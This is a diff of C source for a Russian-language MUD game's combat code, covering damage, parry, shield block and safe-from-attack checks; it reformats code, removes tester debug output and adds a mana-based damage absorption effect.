 	dam -= dam / 4;
     }
@@ -2703,27 +2673,24 @@ int adv_dam(CHAR_DATA *ch, CHAR_DATA *victim, int dam, int dt, int dam_type,
     /*
      * Check for parry, and dodge.
      */
-    if (dt >= TYPE_HIT && ch != victim){
-		if (check_mist(ch, victim))
-			return FALSE;
+    if (dt >= TYPE_HIT && ch != victim)
+    {
+	if (check_mirror_image(ch, victim))
+	    return FALSE;
 
-		if (check_mirror_image(ch, victim))
-			return FALSE;
+	if (check_shield_block(ch, victim, weapon))
+	    return FALSE;
 
-		if (check_shield_block(ch, victim, weapon))
-			return FALSE;
+	if (check_dodge(ch, victim))
+	    return FALSE;
 
-		if (check_dodge(ch, victim))
-			return FALSE;
-
-
-
-		if (dt != gsn_cleave){
-			if (check_parry(ch, victim, weapon))
-			return FALSE;
-			if (check_fight_off(ch, victim))
-			return FALSE;
-		}
+	if (dt != gsn_cleave)
+	{
+	    if (check_parry(ch, victim, weapon))
+		return FALSE;
+	    if (check_fight_off(ch, victim))
+		return FALSE;
+	}
     }
 
     /*
@@ -2747,7 +2714,7 @@ int adv_dam(CHAR_DATA *ch, CHAR_DATA *victim, int dam, int dt, int dam_type,
 	case MAT_WOOD:
 	    d = check_immune(victim, DAM_WOOD);
 	    break;
-	    /*case MAT_STEEL:*/
+	    //	case MAT_STEEL:
 	case MAT_IRON:
 	    d = check_immune(victim, DAM_IRON);
 	    break;
@@ -2761,22 +2728,21 @@ int adv_dam(CHAR_DATA *ch, CHAR_DATA *victim, int dam, int dt, int dam_type,
 
     dam = UMAX(0, dam_new);
 
-    /*понижение урона, ибо бьют больно шибко...
-    */
+    //понижение урона, ибо бьют больно шибко...
     if (ch->level > 10 && dam > 4)
 	dam = dam * 3/4;
 
     if (show)
 	dam_message(ch, victim, dam, dt, immune, weapon);
 
-    {	
+    {
 	CHAR_DATA *orig;
 
 	orig = IS_SWITCHED(ch) ? ch = CH(ch->desc) : ch;
 
 	if (!IS_NPC(orig) && orig->pcdata)
 	    orig->pcdata->dam_tick += dam;
-    }    	
+    }
 
 
 
@@ -2791,6 +2757,17 @@ int adv_dam(CHAR_DATA *ch, CHAR_DATA *victim, int dam, int dt, int dam_type,
      * Hurt the victim.
      * Inform the victim of his new state.
      */
+
+    if(IS_AFFECTED(victim, AFF_ENERGY_COVER))
+    {
+	int dammana = dam/3;
+
+	if (victim->mana >= dammana)
+	{
+		dam -= dammana;
+		victim->mana -= dammana;
+	}
+    }
 
     victim->hit -= dam;
 
@@ -2933,7 +2910,11 @@ int adv_dam(CHAR_DATA *ch, CHAR_DATA *victim, int dam, int dt, int dam_type,
 	{
 	    int xp, mult;
 
-	    sprintf(buff, "%s killed by %s at %d",
+	    if (victim == ch)
+		sprintf(buff, "%s dies at %d", victim->name,
+		    victim->in_room ? victim->in_room->vnum : 0);
+	    else
+		sprintf(buff, "%s killed by %s at %d",
 		    victim->name,
 		    (IS_NPC(ch) ? ch->short_descr : ch->name),
 		    ch->in_room ? ch->in_room->vnum : 0);
@@ -2966,11 +2947,11 @@ int adv_dam(CHAR_DATA *ch, CHAR_DATA *victim, int dam, int dt, int dam_type,
 		gain_exp(victim, 0 - xp, FALSE);
 
 		/*Снимаем экспу с чарующего чара */
-		if (!IS_NPC(victim) 
-		&& IS_AFFECTED(victim, AFF_CHARM) 
+		if (!IS_NPC(victim)
+		&& IS_AFFECTED(victim, AFF_CHARM)
 		&& victim->master != NULL
 		&& !IS_NPC(victim->master))
-		{       
+		{
 		    xp = (victim->master->level - victim->level) * 500;
 		    if (xp > 3000) 	/* (разница больше 6 уровеней) 6 * 500 = 3000 */
 		    {
@@ -2978,7 +2959,7 @@ int adv_dam(CHAR_DATA *ch, CHAR_DATA *victim, int dam, int dt, int dam_type,
 				xp, hours(xp, TYPE_POINTS));
 			send_to_char(buff, victim->master);
 			gain_exp(victim->master, 0 - xp, FALSE);
-		    }		    
+		    }
 		}
 	    }
 	}
@@ -3014,7 +2995,7 @@ int adv_dam(CHAR_DATA *ch, CHAR_DATA *victim, int dam, int dt, int dam_type,
     {
 	if (IS_NPC(victim) && dam > 0 && victim->wait < PULSE_VIOLENCE / 2 &&
 	    ((IS_SET(victim->act, ACT_WIMPY)
-	      && number_bits(2) == 0
+	      && number_bits(3) == 7
 	      && victim->hit < victim->max_hit / 5)
 	     || (IS_AFFECTED(victim, AFF_CHARM)
 		 && victim->master != NULL
@@ -3039,12 +3020,9 @@ int adv_dam(CHAR_DATA *ch, CHAR_DATA *victim, int dam, int dt, int dam_type,
 bool is_safe(CHAR_DATA *ch, CHAR_DATA *victim)
 {
     CHAR_DATA *orig = ch;
-    ROOM_INDEX_DATA *room;
 
     if (victim->in_room == NULL || ch->in_room == NULL)
 	return TRUE;
-
-    room = victim->in_room;
 
     if (IS_SWITCHED(ch))
 	ch = ch->desc->original;
@@ -3084,11 +3062,11 @@ bool is_safe(CHAR_DATA *ch, CHAR_DATA *victim)
 	return TRUE;
     }
 
-    if (!IS_NPC(ch) && (ch->pcdata->successed == 0) && (!IS_NPC(victim) || (victim->master != NULL && victim->master != ch)))
+/*     if (!IS_NPC(ch) && (ch->pcdata->successed == 0) && (!IS_NPC(victim) || (victim->master != NULL && victim->master != ch)))
     {
 		send_to_char("Сначала пройди одобрение у Богов. Набери {y? одобрение{x.\n\r", ch);
 		return TRUE;
-    }
+    } */
 
 
     if (is_affected(ch, gsn_dissolve) && !IS_NPC(victim) && !IS_NPC(ch))
@@ -3126,7 +3104,7 @@ bool is_safe(CHAR_DATA *ch, CHAR_DATA *victim)
 	}
 
 	if (is_nopk(victim) && IS_NPC(ch) && (RIDDEN(ch) || ch->mount))
-	    return TRUE;	 
+	    return TRUE;
     }
     /*конец проверок на ноуПК*/
 
@@ -3150,7 +3128,7 @@ bool is_safe(CHAR_DATA *ch, CHAR_DATA *victim)
 	}
 
 	if (victim->in_room && IS_SET(victim->in_room->room_flags, ROOM_GUILD) && IS_SET(ch->in_room->room_flags, ROOM_GUILD) && ch->fighting == NULL)
-	{   	
+	{
 		if (ch->level < 15)
 		{
 			send_to_char("Тебе еще рано нападать на других существ в гильдиях.\n\r", ch);
@@ -3164,7 +3142,7 @@ bool is_safe(CHAR_DATA *ch, CHAR_DATA *victim)
 		send_to_char("Чем ты занимаешься в своей Гильдии?? Гильдмастер проклинает тебя!\n\r", ch);
 	    ch->count_guild_attacks++;
 	}
-    }	
+    }
 
     /* killing mobiles */
     if (IS_NPC(victim))
@@ -3271,12 +3249,9 @@ bool is_safe(CHAR_DATA *ch, CHAR_DATA *victim)
 bool is_safe_spell(CHAR_DATA *ch, CHAR_DATA *victim, bool area)
 {
     CHAR_DATA *orig = ch;
-    ROOM_INDEX_DATA *room;
 
     if (victim->in_room == NULL || ch->in_room == NULL)
 	return TRUE;
-
-    room = victim->in_room;
 
     if (IS_SWITCHED(ch))
 	ch = ch->desc->original;
@@ -3316,11 +3291,11 @@ bool is_safe_spell(CHAR_DATA *ch, CHAR_DATA *victim, bool area)
 		return TRUE;
 	}
 
-	if (!IS_NPC(ch) && (ch->pcdata->successed == 0) && (!IS_NPC(victim) || (victim->master != NULL && victim->master != ch)))
+/* 	if (!IS_NPC(ch) && (ch->pcdata->successed == 0) && (!IS_NPC(victim) || (victim->master != NULL && victim->master != ch)))
 	{
 		send_to_char("Сначала получи одобрение у Богов. Набери {y? одобрение{x.\n\r", ch);
 		return TRUE;
-	}
+	} */
 
 
     if (victim->in_room && !IS_SET(victim->in_room->room_flags, ROOM_ARENA))
@@ -3628,17 +3603,15 @@ bool check_parry(CHAR_DATA *ch, CHAR_DATA *victim, OBJ_DATA *weapon)
     OBJ_DATA *obj;
     OBJ_DATA *obj2;
     int chance = 1, chance2 = 1;
-    int random_chance;
-    char buf[MAX_STRING_LENGTH];
 
     if (!IS_AWAKE(victim) || (chance = get_skill(victim, gsn_parry)) < 1)
 	return FALSE;
 
     if (!IS_NPC(victim))
-        chance *= prof_parry[victim->classid];
+        chance *= prof_parry[victim->class];
 
-    obj = get_eq_char(victim, WEAR_WIELD);              /* Основаная пуха */
-    obj2 = get_eq_char(victim, WEAR_SECONDARY);         /* Вторая Пуха */
+    obj = get_eq_char(victim, WEAR_WIELD);
+    obj2 = get_eq_char(victim, WEAR_SECONDARY);
 
     if (!IS_NPC(victim) && IS_NPC(ch) && ch->level > 45)
     	chance /= 1.5; /* Some fix */
@@ -3661,169 +3634,144 @@ bool check_parry(CHAR_DATA *ch, CHAR_DATA *victim, OBJ_DATA *weapon)
     if (!can_see(victim, ch))
 	chance /= 1.6;
 
-    if (weapon == NULL) {           // Нас бьют голыми руками, а мы с оружием
-	    /* Парирование голых рук */
-	    if ((obj != NULL && obj->item_type == ITEM_WEAPON) || (obj2 != NULL && obj2->item_type == ITEM_WEAPON))
-		    return FALSE;
-    } else {
-	    /* Наше умение владеть оружием */
+    if (weapon == NULL)
+    {
+	//Парирование голых рук
+	if ((obj != NULL && obj->item_type == ITEM_WEAPON)
+	|| (obj2 != NULL && obj2->item_type == ITEM_WEAPON))
+		return FALSE;
+    }
+    else
+    {
+	//Умение владеть оружием нападающего
     	chance = chance * URANGE(90, get_weapon_skill(victim, weapon->value[0]), 100) / 100;
 
-    	/*Если нет мастера второго оружия */
-    	chance2 = chance * URANGE(80, get_skill(victim, gsn_secondary_mastery), 100) / 150; /* 0,53 - 0,66 парирование второй рукой */
+    	//Если нет мастера второго оружия
+    	chance2 = chance * URANGE(80, get_skill(victim, gsn_secondary_mastery), 100) / 150;
 
+    	if ((obj != NULL) && (obj->item_type == ITEM_WEAPON))
+    	{
+		if (obj->value[0] >= MAX_WEAPON_TYPE)
+		{
+	    		bugf("victim's [%s] primary weapon [vnum %d] type (%d) >= MAX_WEAPON_TYPE (%d)",
+		 		IS_NPC(victim) ? victim->short_descr : victim->name,
+		 		obj->pIndexData->vnum, obj->value[0], MAX_WEAPON_TYPE);
+	    		return FALSE;
+		}
 
-        /* ПАРИНГ ОСНОВНОЙ ПУХОЙ*/
-    	if ((obj != NULL) && (obj->item_type == ITEM_WEAPON)){
-            if (obj->value[0] >= MAX_WEAPON_TYPE){
-                bugf("victim's [%s] primary weapon [vnum %d] type (%d) >= MAX_WEAPON_TYPE (%d)",
-                IS_NPC(victim) ? victim->short_descr : victim->name,
-                obj->pIndexData->vnum, obj->value[0], MAX_WEAPON_TYPE);
-                return FALSE;
-            }
+		if (weapon->value[0] >= MAX_WEAPON_TYPE)
+		{
+	    		bugf("aggressor's [%s] weapon [vnum %d] type (%d) >= MAX_WEAPON_TYPE (%d)",
+		 		IS_NPC(ch) ? ch->short_descr : ch->name,
+		 		weapon->pIndexData->vnum, weapon->value[0], MAX_WEAPON_TYPE);
+	    		return FALSE;
+		}
 
-            if (weapon->value[0] >= MAX_WEAPON_TYPE){
-                    bugf("aggressor's [%s] weapon [vnum %d] type (%d) >= MAX_WEAPON_TYPE (%d)",
-                    IS_NPC(ch) ? ch->short_descr : ch->name,
-                    weapon->pIndexData->vnum, weapon->value[0], MAX_WEAPON_TYPE);
-                    return FALSE;
-            }
+		chance *= (float) get_weapon_skill(victim, get_weapon_sn(victim, FALSE)) / 100;
+		chance *= c_parry[obj->value[0]][weapon->value[0]];
 
-            chance *= (float) get_weapon_skill(victim, get_weapon_sn(victim, FALSE)) / 100;	/* ???*/
-            chance *= c_parry[obj->value[0]][weapon->value[0]];
+		if (IS_WEAPON_STAT(weapon, WEAPON_TWO_HANDS)
+			&& get_eq_char(ch, WEAR_SECONDARY) == NULL
+			&& get_eq_char(ch, WEAR_SHIELD) == NULL
+			&& !IS_WEAPON_STAT(obj, WEAPON_TWO_HANDS))
+    			chance *= 0.9;
 
-            /*Если враг с двуручником, без второй пухи и без щита, а мы не с двуручником, то у нас -10% к парингу основной пухой - хрень полная насчет щита!!! */
-            if (IS_WEAPON_STAT(weapon, WEAPON_TWO_HANDS) && get_eq_char(ch, WEAR_SECONDARY) == NULL	&& get_eq_char(ch, WEAR_SHIELD) == NULL	&& !IS_WEAPON_STAT(obj, WEAPON_TWO_HANDS))
-                    chance *= 0.9;
+		if (IS_WEAPON_STAT(obj, WEAPON_TWO_HANDS)
+			&& obj2 == NULL
+			&& get_eq_char(victim, WEAR_SHIELD) == NULL)
+	    		chance *= 1.3*(0.3 + (float) get_curr_stat(victim, STAT_STR) / MAX_STAT);
 
-            /*Если у нас основаня пуха двуручная и нет втрой пухи и мы без щита*/
-            if (IS_WEAPON_STAT(obj, WEAPON_TWO_HANDS) && obj2 == NULL && get_eq_char(victim, WEAR_SHIELD) == NULL)
-                    chance *= 1.3*(0.3 + (float) get_curr_stat(victim, STAT_STR) / MAX_STAT);
+		chance += (get_obj_weight(obj) - get_obj_weight(weapon)) / 40;
+		if (!IS_NPC(victim))
+	    		chance += fwr_parry[obj->value[0] - 1][victim->race - 1];
 
-            chance += (get_obj_weight(obj) - get_obj_weight(weapon)) / 40;
+    		chance = UMIN(90, chance);
 
-            if (!IS_NPC(victim)){
-                chance += fwr_parry[obj->value[0] - 1][victim->race - 1];
-            }
+//	printf_to_char("{B(Паринг1 %d){x",victim,chance);
 
-                chance = UMIN(90, chance);
-
-            /*	printf_to_char("{B(Паринг1 %d){x",victim,chance);*/
-
-            random_chance = number_percent();
-            sprintf(buf, "{B(Паринг: %d/%d) {x", chance, random_chance);
-
-            if (random_chance < chance){
-                /* Отладка для тестеров в immdamage*/
-                if (!IS_NPC(victim) && IS_SET(victim->act, PLR_SHOW_DAMAGE)) {
-                    strcat(buf, "Ты парируешь атаку $n1.");
-                    act(buf,  ch, NULL, victim, TO_VICT  );
-                } else {
-                    act("Ты парируешь атаку $n1.",  ch, NULL, victim, TO_VICT  );
-                }
-
-                act("$N парирует твою атаку.", ch, NULL, victim, TO_CHAR  );
-                act("$N парирует атаку $n1.", ch, NULL, victim, TO_NOTVICT  );
-                check_improve(victim, ch, gsn_parry, TRUE, 5);
-                return TRUE;
-            } else {
-                if (!IS_NPC(victim) && IS_SET(victim->act, PLR_SHOW_DAMAGE)) {
-                    strcat(buf, "Неудачна попытка парировать атаку $n1.");
-                    act(buf,  ch, NULL, victim, TO_VICT  );
-                }
-            }
+		if (number_percent() < chance)
+		{
+	    		act("Ты парируешь атаку $n1.",  ch, NULL, victim, TO_VICT  );
+	    		act("$N парирует твою атаку.", ch, NULL, victim, TO_CHAR  );
+	    		act("$N парирует атаку $n1.", ch, NULL, victim, TO_NOTVICT  );
+	    		check_improve(victim, ch, gsn_parry, TRUE, 5);
+	    		return TRUE;
+		}
     	}
 
-        /* ПАРИНГ ВТОРОЙ ПУХОЙ*/
-    	if ((obj2 != NULL) && (obj2->item_type == ITEM_WEAPON)){
-            if (obj2->value[0] >= MAX_WEAPON_TYPE){
-                    bugf("victim's [%s] primary weapon [vnum %d] type (%d) >= MAX_WEAPON_TYPE (%d)",
-                    IS_NPC(victim) ? victim->short_descr : victim->name,
-                    obj2->pIndexData->vnum, obj2->value[0], MAX_WEAPON_TYPE);
-                    return FALSE;
-            }
+//Проверка на второе оружие
+    	if ((obj2 != NULL) && (obj2->item_type == ITEM_WEAPON))
+    	{
+		if (obj2->value[0] >= MAX_WEAPON_TYPE)
+		{
+	    		bugf("victim's [%s] primary weapon [vnum %d] type (%d) >= MAX_WEAPON_TYPE (%d)",
+		 		IS_NPC(victim) ? victim->short_descr : victim->name,
+		 		obj2->pIndexData->vnum, obj2->value[0], MAX_WEAPON_TYPE);
+	    		return FALSE;
+		}
 
-            if (weapon->value[0] >= MAX_WEAPON_TYPE){
-                    bugf("aggressor's [%s] weapon [vnum %d] type (%d) >= MAX_WEAPON_TYPE (%d)",
-                    IS_NPC(ch) ? ch->short_descr : ch->name,
-                    weapon->pIndexData->vnum, weapon->value[0], MAX_WEAPON_TYPE);
-                    return FALSE;
-            }
+		if (weapon->value[0] >= MAX_WEAPON_TYPE)
+		{
+	    		bugf("aggressor's [%s] weapon [vnum %d] type (%d) >= MAX_WEAPON_TYPE (%d)",
+		 		IS_NPC(ch) ? ch->short_descr : ch->name,
+		 		weapon->pIndexData->vnum, weapon->value[0], MAX_WEAPON_TYPE);
+	    		return FALSE;
+		}
 
-            chance2 *= (float) get_weapon_skill(victim, get_weapon_sn(victim, TRUE)) / 120;
-            chance2 *= c_parry[obj2->value[0]][weapon->value[0]];
+		chance2 *= (float) get_weapon_skill(victim, get_weapon_sn(victim, TRUE)) / 120;
+		chance2 *= c_parry[obj2->value[0]][weapon->value[0]];
 
-            /*Если враг с двуручником, без второй пухи и без щита, а мы не с двуручником, то у нас -20% к парингу второй пухой - хрень полная, насчет щита!!! */
-            if (IS_WEAPON_STAT(weapon, WEAPON_TWO_HANDS) && get_eq_char(ch, WEAR_SECONDARY) == NULL	&& get_eq_char(ch, WEAR_SHIELD) == NULL)
-                    chance *= 0.8;
+		if (IS_WEAPON_STAT(weapon, WEAPON_TWO_HANDS)
+			&& get_eq_char(ch, WEAR_SECONDARY) == NULL
+			&& get_eq_char(ch, WEAR_SHIELD) == NULL)
+    			chance *= 0.8;
 
-            chance2 += (get_obj_weight(obj2) - get_obj_weight(weapon)) / 30;
+		chance2 += (get_obj_weight(obj2) - get_obj_weight(weapon)) / 30;
 
-            if (!IS_NPC(victim)){
-                chance2 += fwr_parry[obj2->value[0] - 1][victim->race - 1];
-            }
+		if (!IS_NPC(victim))
+	    		chance2 += fwr_parry[obj2->value[0] - 1][victim->race - 1];
 
+    		chance2 = UMIN(90, chance2);
 
-                chance2 = UMIN(90, chance2);
+//	printf_to_char("{B(Паринг2 %d){x",victim,chance2);
 
-        /*	printf_to_char("{B(Паринг2 %d){x",victim,chance2);*/
-            random_chance = number_percent();
-            sprintf(buf, "{B(Паринг вторым оружием: %d/%d) {x", chance, random_chance);
-
-            if (random_chance < chance2){
-                /* Отладка для тестеров в immdamage*/
-                if (!IS_NPC(victim) && IS_SET(victim->act, PLR_SHOW_DAMAGE)) {
-                    strcat(buf, "Ты парируешь атаку $n1.");
-                    act(buf,  ch, NULL, victim, TO_VICT  );
-                } else {
-                    act("Ты парируешь атаку $n1.",  ch, NULL, victim, TO_VICT  );
-                }
-
-                act("$N парирует твою атаку.", ch, NULL, victim, TO_CHAR  );
-                act("$N парирует атаку $n1.", ch, NULL, victim, TO_NOTVICT  );
-                check_improve(victim, ch, gsn_parry, TRUE, 5);
-                return TRUE;
-            } else {
-                if (!IS_NPC(victim) && IS_SET(victim->act, PLR_SHOW_DAMAGE)) {
-                    strcat(buf, "Неудачна попытка парировать атаку $n1.");
-                    act(buf,  ch, NULL, victim, TO_VICT  );
-                }
-            }
+		if (number_percent() < chance2)
+		{
+	    		act("Ты парируешь атаку $n1.",  ch, NULL, victim, TO_VICT  );
+	    		act("$N парирует твою атаку.", ch, NULL, victim, TO_CHAR  );
+	    		act("$N парирует атаку $n1.", ch, NULL, victim, TO_NOTVICT  );
+	    		check_improve(victim, ch, gsn_parry, TRUE, 5);
+	    		return TRUE;
+		}
     	}
 
     }
 
     /* Эта проверка, только если нет ни основного, ни второго оружия. */
-    /* Парирование голыми руками */
-    if ((obj == NULL || obj->item_type != ITEM_WEAPON) && (obj2 == NULL || obj2->item_type != ITEM_WEAPON)){
-        chance *= (float) get_skill(victim, gsn_hand_to_hand) / 130;
-        if (weapon == NULL){
-            chance *= c_parry[0][0];
-        } else {
-            chance *= c_parry[0][weapon->value[0]];
-        }
+    //Парирование голыми руками
 
-        chance = UMIN(90, chance);
+    if ((obj == NULL || obj->item_type != ITEM_WEAPON)
+    && (obj2 == NULL || obj2->item_type != ITEM_WEAPON))
+    {
+	chance *= (float) get_skill(victim, gsn_hand_to_hand) / 130;
+	if (weapon == NULL)
+		chance *= c_parry[0][0];
+	else
+		chance *= c_parry[0][weapon->value[0]];
 
-        /*	printf_to_char("{B(Паринг3 %d){x",victim,chance);*/
-		random_chance = number_percent();
-		sprintf(buf, "{B(Паринг голыми руками: %d/%d) {x", chance, random_chance);
-        if (random_chance < chance){
-			/* Отладка для тестеров в immdamage*/
-			if (!IS_NPC(victim) && IS_SET(victim->act, PLR_SHOW_DAMAGE)) {
-				strcat(buf, "Ты парируешь атаку $n1.");
-				act(buf,  ch, NULL, victim, TO_VICT  );
-			} else {
-				act("Ты парируешь атаку $n1.",  ch, NULL, victim, TO_VICT  );
-			}
+    	chance = UMIN(90, chance);
 
-            act("$N парирует твою атаку.", ch, NULL, victim, TO_CHAR  );
-            act("$N парирует атаку $n1.", ch, NULL, victim, TO_NOTVICT  );
-			check_improve(victim, ch, gsn_parry, TRUE, 5);
-			return TRUE;
-        }
+//	printf_to_char("{B(Паринг3 %d){x",victim,chance);
+
+	if (number_percent() < chance)
+	{
+    		act("Ты парируешь атаку $n1.",  ch, NULL, victim, TO_VICT  );
+    		act("$N парирует твою атаку.", ch, NULL, victim, TO_CHAR  );
+    		act("$N парирует атаку $n1.", ch, NULL, victim, TO_NOTVICT  );
+    		check_improve(victim, ch, gsn_parry, TRUE, 5);
+    		return TRUE;
+	}
     }
-
     return FALSE;
 }
 
@@ -3863,8 +3811,8 @@ static float race_block[MAX_PC_RACE][3] =
     { 1.2, 1.0, 0.8 }, /* Drow */
     { 1.0, 1.0, 1.0 }, /* Vamp   */
     { 1.0, 1.0, 1.0 },  /* Lycan   */
-    { 0.7, 1.0, 1.3 }, /* Zombie  */    
-    { 1.0, 1.0, 1.0 } /* Tigguan */        
+    { 0.7, 1.0, 1.3 }, /* Zombie  */
+    { 1.0, 1.0, 1.0 } /* Tigguan */
 };
 
 
@@ -3878,11 +3826,8 @@ static float prof_block[MAX_CLASS] =
 bool check_shield_block(CHAR_DATA *ch, CHAR_DATA *victim, OBJ_DATA *weapon)
 {
     int shn = 0, chance = 0;
-    int random_chance;
     float dex_c, str_c;
     OBJ_DATA *shield;
-    char buf[MAX_STRING_LENGTH];
-
 
     if (!IS_AWAKE(victim) || (chance = get_skill(victim, gsn_shield_block)) < 1)
         return FALSE;
@@ -3891,32 +3836,32 @@ bool check_shield_block(CHAR_DATA *ch, CHAR_DATA *victim, OBJ_DATA *weapon)
         return FALSE;
 
     if (!IS_NPC(victim))
-        chance *= prof_block[victim->classid];
+        chance *= prof_block[victim->class];
 
     chance += (victim->level - ch->level) * 2;
 
     chance /= 2;
 
-/*Вводим коэффициент зависимости массы щита и типа оружия. 
-*Разбиваем на 3 части. 0 легкий, 1 средний, 2 тяжелый.
-*Ставится ограничение массы щита. Не более 599.
-*На легкие щиты влияет больше ловкость, меньше сила
-*На средние щиты влияет ловкость и сила одинаково
-*На тяжелые щиты влияет меньше ловкость и больше сила
-*/
+//Вводим коэффициент зависимости массы щита и типа оружия.
+//Разбиваем на 3 части. 0 легкий, 1 средний, 2 тяжелый.
+//Ставится ограничение массы щита. Не более 599.
+//На легкие щиты влияет больше ловкость, меньше сила
+//На средние щиты влияет ловкость и сила одинаково
+//На тяжелые щиты влияет меньше ловкость и больше сила
+
     shn = UMIN(599, shield->weight) / 200;
     dex_c = 0.3 + (float) get_curr_stat(victim, STAT_DEX) / MAX_STAT;
     str_c = 0.3 + (float) get_curr_stat(victim, STAT_STR) / MAX_STAT;
 
-    if (weapon != NULL){
-        chance *= w_block[weapon->value[0]][shn];
-    } else {
-        chance *= w_block[0][shn];
-    }
+    if (weapon != NULL)
+	chance *= w_block[weapon->value[0]][shn];
+    else
+ 	chance *= w_block[0][shn];
 
     chance *= race_block[victim->race - 1][shn];
 
-    chance *= (float) (shn == 0 ? (2 * dex_c + str_c) / 3 : (shn == 1 ? (dex_c + str_c) / 2 : (dex_c + 2 * str_c) / 3));
+    chance *= (float) (shn == 0 ? (2 * dex_c + str_c) / 3
+				: (shn == 1 ? (dex_c + str_c) / 2 : (dex_c + 2 * str_c) / 3));
 
     chance *= get_style_multiplier(victim);
     chance *= get_style_multiplier(ch);
@@ -3926,95 +3871,70 @@ bool check_shield_block(CHAR_DATA *ch, CHAR_DATA *victim, OBJ_DATA *weapon)
     if (!can_see(victim, ch))
         chance /= 1.5;
 
-    /*	printf_to_char("{R(Блок %d){x",victim,chance);*/
-    random_chance = number_percent();
-    sprintf(buf, "{B(Блок: %d/%d) {x", chance, random_chance);
+//	printf_to_char("{R(Блок %d){x",victim,chance);
 
-    if (random_chance >= chance){
-        /* Для тестирования в immdamage*/
-        if (!IS_NPC(victim) && IS_SET(victim->act, PLR_SHOW_DAMAGE)) {
-            strcat(buf, "Неудачная попытка блокировать щитом атаку $n1.");
-            act(buf, ch, NULL, victim, TO_VICT);
-        }
+    if (number_percent() >= chance)
         return FALSE;
-    }
 
-
-
-    
-    /***************************************************************************
-    * ВЫБИТЬ ЩИТ
-    ***************************************************************************/
-    if (weapon != NULL && (weapon->value[0] == WEAPON_AXE || weapon->value[0] == WEAPON_POLEARM
-                           || weapon->value[0] == WEAPON_MACE || weapon->value[0] == WEAPON_FLAIL)){
+    if (weapon != NULL &&
+        (weapon->value[0] == WEAPON_AXE || weapon->value[0] == WEAPON_POLEARM
+         || weapon->value[0] == WEAPON_MACE || weapon->value[0] == WEAPON_FLAIL))
+    {
         int dt, chance;
-        AFFECT_DATA *paf;
+	AFFECT_DATA *paf;
 
-        if (is_lycanthrope(ch)  && ((paf = affect_find(ch->affected, gsn_claws)) != NULL)){
-            dt = paf->bitvector;
-        } else {
-            dt = attack_table[weapon->value[3]].damage;
-        }
+	if (is_lycanthrope(ch)
+	    && ((paf = affect_find(ch->affected, gsn_claws)) != NULL))
+	    dt = paf->bitvector;
+	else
+	    dt = attack_table[weapon->value[3]].damage;
 
-        if (dt == DAM_SLASH || dt == DAM_BASH || dt == DAM_PIERCE){
-            chance = (((IS_WEAPON_STAT(weapon, WEAPON_TWO_HANDS) ? 3 : 2) * weapon->weight - shield->weight)/30 + get_curr_stat(ch, STAT_STR)/3)/check_material(shield, dt);
-            chance = UMIN(3,chance);
-            chance /= 1.5;
+        if (dt == DAM_SLASH || dt == DAM_BASH || dt == DAM_PIERCE)
+        {
+            chance = (((IS_WEAPON_STAT(weapon, WEAPON_TWO_HANDS) ? 3 : 2) * weapon->weight - shield->weight)/30
+                      + get_curr_stat(ch, STAT_STR)/3)/check_material(shield, dt);
+	    chance = UMIN(3,chance);
+	    chance /= 1.5;
 
-            if (number_percent() < chance ){
-                if (!IS_OBJ_STAT(shield, ITEM_NOREMOVE)){
+            if (number_percent() < chance )
+            {
+		if (!IS_OBJ_STAT(shield, ITEM_NOREMOVE))
+		{
 
-                    act("{WТы выбиваешь щит $N1!{x",  ch, NULL, victim, TO_CHAR  );
-                    act("{W$n выбивает твой щит!{x", ch, NULL, victim,  TO_VICT  );
-                    act("{W$n выбивает щит $N1!{x", ch, NULL, victim,  TO_NOTVICT );
+	                act("{WТы выбиваешь щит $N1!{x",  ch, NULL, victim, TO_CHAR  );
+                	act("{W$n выбивает твой щит!{x", ch, NULL, victim,  TO_VICT  );
+                	act("{W$n выбивает щит $N1!{x", ch, NULL, victim,  TO_NOTVICT );
 
-                    obj_from_char(shield, TRUE);
-                    if (IS_OBJ_STAT(shield, ITEM_NODROP) || IS_OBJ_STAT(shield, ITEM_INVENTORY)){
-                        obj_to_char(shield, victim);
-                    } else {
-                        obj_to_room(shield, victim->in_room);
-                        if (IS_NPC(victim) && victim->wait == 0 && can_see_obj(victim, shield))
-                            get_obj(victim, shield, NULL, FALSE);
-                    }
-                    return FALSE;
-                }
+			obj_from_char(shield, TRUE);
+			if (IS_OBJ_STAT(shield, ITEM_NODROP) || IS_OBJ_STAT(shield, ITEM_INVENTORY))
+				obj_to_char(shield, victim);
+			else
+			{
+				obj_to_room(shield, victim->in_room);
+				if (IS_NPC(victim) && victim->wait == 0 && can_see_obj(victim, shield))
+					get_obj(victim, shield, NULL, FALSE);
+			}
+	                return FALSE;
+		}
+
+/*
+//отключаем разбивание щита, взамен делаем его дизарм
+                act("{WТы разбиваешь щит $N1!{x",  ch, NULL, victim, TO_CHAR  );
+                act("{W$n разбивает твой щит!{x", ch, NULL, victim,  TO_VICT  );
+                act("{W$n разбивает щит $N1!{x", ch, NULL, victim,  TO_NOTVICT );
+                extract_obj(shield, TRUE, TRUE);
+                return FALSE;
+*/
             }
         }
     }
 
-
-    /*********************************************************************************
-    * РАЗБИТЬ ЩИТ
-    **********************************************************************************
-    *
-    *отключаем разбивание щита, взамен делаем его дизарм
-    *
-    *            act("{WТы разбиваешь щит $N1!{x",  ch, NULL, victim, TO_CHAR  );
-    *            act("{W$n разбивает твой щит!{x", ch, NULL, victim,  TO_VICT  );
-    *            act("{W$n разбивает щит $N1!{x", ch, NULL, victim,  TO_NOTVICT );
-    *            extract_obj(shield, TRUE, TRUE);
-    *            return FALSE;
-    */
-
-    /* Отладку для тестеров в immdamage, что бы видели какой % блока прошел*/
-    if (!IS_NPC(victim) && IS_SET(victim->act, PLR_SHOW_DAMAGE)){
-        strcat(buf, "Ты блокируешь щитом атаку $n1.");
-        act(buf, ch, NULL, victim, TO_VICT);
-    } else {
-        act("Ты блокируешь щитом атаку $n1.",  ch, NULL, victim, TO_VICT  );
-    }
-
-
+    act("Ты блокируешь щитом атаку $n1.",  ch, NULL, victim, TO_VICT  );
     act("$N блокирует щитом твою атаку.", ch, NULL, victim,  TO_CHAR  );
     act("$N блокирует щитом атаку $n1.",  ch, NULL, victim, TO_NOTVICT  );
     check_improve(victim, ch, gsn_shield_block, TRUE, 5);
     return TRUE;
 }
-
-
-/* #######################################################################################
-/*
-
 
 
 /* Dodge race-race */
@@ -4033,7 +3953,7 @@ static int race_dodge[MAX_PC_RACE][MAX_PC_RACE] =
     { 0,  0,  0,  0,  0,  0,  0,  0,  0,  0,  0,  0, 0 },  /* Vampire  */
     { 0,  0,  0,  0,  0,  0,  0,  0,  0,  0,  0,  0, 0 },  /* Lycanthrope */
